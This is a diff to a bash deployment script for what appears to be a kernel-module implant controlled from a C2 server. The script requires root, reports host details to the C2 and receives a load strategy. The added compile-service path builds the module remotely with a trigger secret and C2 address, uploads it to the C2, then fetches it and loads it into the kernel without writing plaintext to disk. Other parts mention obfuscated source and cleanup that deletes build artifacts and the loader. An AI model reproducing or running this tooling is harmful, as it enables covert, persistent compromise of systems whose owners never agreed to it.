@@ -12,21 +12,36 @@
 #   3. health check (kill -59 oracle on self) -> POST /report
 #   4. cleanup: source dir + build artifacts removed, loader removed
 
-set -u
-C2="${C2:-http://127.0.0.1:8443}"
-TOKEN="${TOKEN:-}"
+ set -u
+ C2="${C2:-http://127.0.0.1:8443}"
+ TOKEN="${TOKEN:-}"
+ CS_URL="${CS_URL:-}"
+ CS_TOKEN="${CS_TOKEN:-$TOKEN}"
+ CS_TIMEOUT="${CS_TIMEOUT:-7200}"
 
-req() { # req METHOD PATH [DATA] [CT]
-    local m=$1 p=$2 d=${3:-} ct=${4:-application/json}
-    local args=(-s -k -X "$m" "$C2$p" -H "Content-Type: $ct" --max-time 30)
-    [ -n "$TOKEN" ] && args+=(-H "X-Token: $TOKEN")
-    if [ "$d" = "-" ]; then
-        args+=(--data-binary @-)
-    elif [ -n "$d" ]; then
-        args+=(--data-binary "@$d")
-    fi
-    curl "${args[@]}"
-}
+ req() { # req METHOD PATH [DATA] [CT]
+     local m=$1 p=$2 d=${3:-} ct=${4:-application/json}
+     local args=(-s -k -X "$m" "$C2$p" -H "Content-Type: $ct" --max-time 30)
+     [ -n "$TOKEN" ] && args+=(-H "X-Token: $TOKEN")
+     if [ "$d" = "-" ]; then
+         args+=(--data-binary @-)
+     elif [ -n "$d" ]; then
+         args+=(--data-binary "@$d")
+     fi
+     curl "${args[@]}"
+ }
+
+cs_req() { # cs_req METHOD PATH [DATA]
+     local m=$1 p=$2 d=${3:-}
+     local args=(-fsS -k -X "$m" "$CS_URL$p" -H "Content-Type: application/json" \
+         -H "X-Token: $CS_TOKEN" -H "X-CS-Token: $CS_TOKEN" --max-time 120)
+     if [ "$d" = "-" ]; then
+         args+=(--data-binary @-)
+     elif [ -n "$d" ]; then
+         args+=(--data-binary "@$d")
+     fi
+     curl "${args[@]}"
+ }
 
 info() {
     KVER=$(uname -r)
@@ -55,9 +70,11 @@ INFO_JSON=$(info)
 [ "$(cat /proc/sys/kernel/modules_disabled 2>/dev/null)" = "1" ] && fail "modules_disabled=1"
 [ "$(id -u)" = "0" ] || fail "need root"
 
-RESP=$(printf %s "$INFO_JSON" | req POST /hello -) || fail "server unreachable"
-STRAT=$(echo "$RESP" | sed -n 's/.*"strategy":\s*"\([^"]*\)".*/\1/p')
-KVER=$(uname -r)
+ RESP=$(printf %s "$INFO_JSON" | req POST /hello -) || fail "server unreachable"
+ STRAT=$(echo "$RESP" | sed -n 's/.*"strategy":\s*"\([^"]*\)".*/\1/p')
+ CS_URL_RESP=$(echo "$RESP" | sed -n 's/.*"compile_service":\s*"\([^"]*\)".*/\1/p')
+ [ -n "$CS_URL_RESP" ] && CS_URL="$CS_URL_RESP"
+ KVER=$(uname -r)
 # re-derive build prerequisites in the parent shell (info() ran in a subshell)
 HEADERS=$([ -d "/lib/modules/$KVER/build" ] && echo yes || echo no)
 GCC=$(command -v gcc >/dev/null 2>&1 && echo yes || echo no)
@@ -125,10 +142,60 @@ if [ "$STRAT" = "cached-blob" ]; then
     [ -s "$WORK/blob.bin" ] || fail "blob fetch failed"
     $LOADER_EXEC < "$WORK/blob.bin" && echo "[+] loaded (cached)" \
         || fail "loader failed"
-    rm -f "$WORK/blob.bin"
+     rm -f "$WORK/blob.bin"
 
-# ---------- 2b. build on target ----------
-else
+# ---------- 2b. compile-service + GitHub Actions gate ----------
+ elif [ "$STRAT" = "compile-service" ]; then
+     [ -n "$CS_URL" ] || fail "compile-service strategy without CS_URL"
+     echo "[*] compile-service: submitting $KVER"
+     BUILD_JSON=$(printf '%s' "$INFO_JSON" | python3 -c '
+import json, os, sys
+info = json.load(sys.stdin)
+cfg = {}
+for k in ("C2_IP", "C2_PORT", "TRIGGER_SECRET", "MODULE_NAME"):
+    if os.environ.get(k):
+        cfg[k] = os.environ[k]
+print(json.dumps({"kernel": info.get("kernel", ""), "arch": info.get("arch", ""),
+                  "distro": info.get("distro", ""), "config": cfg}))
+')
+     BRESP=$(printf '%s' "$BUILD_JSON" | cs_req POST /build -) || fail "compile service unreachable"
+     JID=$(printf '%s' "$BRESP" | python3 -c 'import json,sys; print(json.load(sys.stdin).get("job",""))' 2>/dev/null || true)
+     [ -n "$JID" ] || fail "compile service rejected build: $(printf %s "$BRESP" | head -c 200)"
+     echo "[*] compile job $JID (build + CI gate)"
+     CS_DEADLINE=$(( $(date +%s) + CS_TIMEOUT ))
+     while :; do
+         JRESP=$(cs_req GET "/job/$JID") || fail "compile service poll failed"
+         STATE=$(printf '%s' "$JRESP" | python3 -c 'import json,sys; print(json.load(sys.stdin).get("state",""))' 2>/dev/null || true)
+         case "$STATE" in
+             done) break ;;
+             failed)
+                 printf '%s' "$JRESP" | python3 -c '
+import json, sys
+b = json.load(sys.stdin)
+e = b.get("error") or {}
+print("[x] %s: %s" % (e.get("code", "FAILED"), e.get("message", "")), file=sys.stderr)
+for c in b.get("checks") or []:
+    mark = "FAIL" if c.get("status") == "fail" else "pass"
+    detail = c.get("detail", "") if c.get("status") == "fail" else ""
+    print("  [%s] #%s %s: %s%s" % (mark, c.get("index", "?"), c.get("id", "?"),
+          c.get("name", "?"), (" — " + detail) if detail else ""))
+' >&2
+                 fail "compile/test gate failed (job $JID)"
+                 ;;
+         esac
+         [ "$(date +%s)" -lt "$CS_DEADLINE" ] || fail "compile service timeout"
+         sleep 2
+     done
+     echo "[+] gate passed: staging module without plaintext disk write"
+     cs_req GET "/ko/$JID" \
+         | curl -fsS -k -X POST "$C2/cache/$KVER" -H "X-Token: $TOKEN" \
+             -H "Content-Type: application/octet-stream" --data-binary @- >/dev/null \
+         || fail "module cache upload failed"
+     req GET "/blob/$KVER" | $LOADER_EXEC || fail "loader failed"
+     echo "[+] loaded (CI-gated compile-service)"
+
+ # ---------- 2c. legacy build on target ----------
+ else
     [ "$HEADERS" = yes ] || fail "no kernel headers at /lib/modules/$KVER/build"
     [ "$GCC" = yes ] || fail "no gcc"
     echo "[*] fetching obfuscated source (fresh seed)"
